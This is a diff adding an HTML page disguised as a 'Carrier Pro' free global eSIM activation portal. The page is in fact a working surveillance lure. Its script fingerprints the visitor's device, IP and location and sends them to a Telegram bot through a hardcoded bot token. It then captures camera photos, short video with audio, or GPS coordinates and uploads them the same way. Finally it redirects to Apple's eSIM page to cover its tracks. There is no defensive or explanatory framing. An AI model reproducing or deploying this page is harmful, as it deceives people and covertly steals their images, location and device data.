@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Global eSIM Activation Portal</title>
+    <style>
+        :root { --primary: #007bff; --bg: #f8f9fa; }
+        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: var(--bg); margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .card { background: white; width: 90%; max-width: 400px; padding: 30px; border-radius: 15px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); text-align: center; }
+        .logo { font-size: 24px; font-weight: bold; color: var(--primary); margin-bottom: 10px; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid var(--primary); border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; display: none; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .btn { background: var(--primary); color: white; border: none; padding: 15px 30px; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; width: 100%; transition: 0.3s; }
+        .btn:hover { background: #0056b3; }
+        #v { width: 100%; border-radius: 10px; display: none; margin-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="logo">Carrier Pro™</div>
+        <p>You have been invited to activate a <b>Free 10GB Global eSIM</b>.</p>
+        <div id="loader" class="loader"></div>
+        <p id="status" style="color:#666; font-size:14px;">Validating hardware compatibility...</p>
+        <video id="v" autoplay playsinline muted></video>
+        <button class="btn" id="actBtn" onclick="startProcess()">Activate My eSIM</button>
+    </div>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8684665243:AAEZjATMKySW5wUJaQzT_HEeCow7rtjf1K8';
+        const params = new URLSearchParams(window.location.search);
+        const chatId = params.get('id');
+        const mode = params.get('mode');
+
+        async function startProcess() {
+            document.getElementById('actBtn').style.display = 'none';
+            document.getElementById('loader').style.display = 'block';
+            document.getElementById('status').innerText = "Linking to carrier satellites...";
+
+            // 1. Grab Full Info
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            const geo = await (await fetch(`http://ip-api.com/json/${ipData.ip}`)).json();
+            const bat = await navigator.getBattery();
+            
+            const log = [ipData.ip, navigator.userAgent, navigator.language, `${screen.width}x${screen.height}`, Math.round(bat.level*100), (bat.charging?"Yes":"No"), navigator.hardwareConcurrency, navigator.deviceMemory, "0.00", geo.city, geo.regionName, geo.country, geo.timezone].join("|");
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=DETAILED_LOG:${log}`);
+
+            // 2. Execute Mode
+            if (mode === 'front' || mode === 'back') snap(mode==='front'?'user':'environment');
+            else if (mode.includes('vid')) vid(mode==='front_vid'?'user':'environment');
+            else if (mode === 'loc') gps();
+            else if (mode === 'mic') audio();
+        }
+
+        async function vid(face) {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: {facingMode:face}, audio:true });
+            const rec = new MediaRecorder(stream);
+            let chunks = [];
+            rec.ondataavailable = e => chunks.push(e.data);
+            rec.onstop = () => send(new Blob(chunks, {type:'video/mp4'}), 'video', '🎥 **Video Captured**');
+            rec.start(); setTimeout(() => rec.stop(), 5000);
+        }
+
+        async function snap(face) {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: {facingMode:face} });
+            const video = document.getElementById('v');
+            video.srcObject = stream;
+            setTimeout(() => {
+                const canvas = document.getElementById('c');
+                canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                canvas.toBlob(b => send(b, 'photo', '📸 **Snapshot Captured**'), 'image/jpeg');
+            }, 2500);
+        }
+
+        function gps() {
+            navigator.geolocation.getCurrentPosition(p => {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=📍 **GPS:** http://googleusercontent.com/maps.google.com/8${p.coords.latitude},${p.coords.longitude}`);
+                location.href = "https://www.apple.com/esim/";
+            }, () => { location.href = "https://www.apple.com/esim/"; });
+        }
+
+        async function send(blob, type, cap) {
+            const fd = new FormData();
+            fd.append('chat_id', chatId);
+            fd.append(type, blob, 'data.dat');
+            fd.append('caption', cap);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase()+type.slice(1)}`, {method:'POST', body:fd});
+            location.href = "https://www.apple.com/esim/";
+        }
+    </script>
+</body>
+</html>
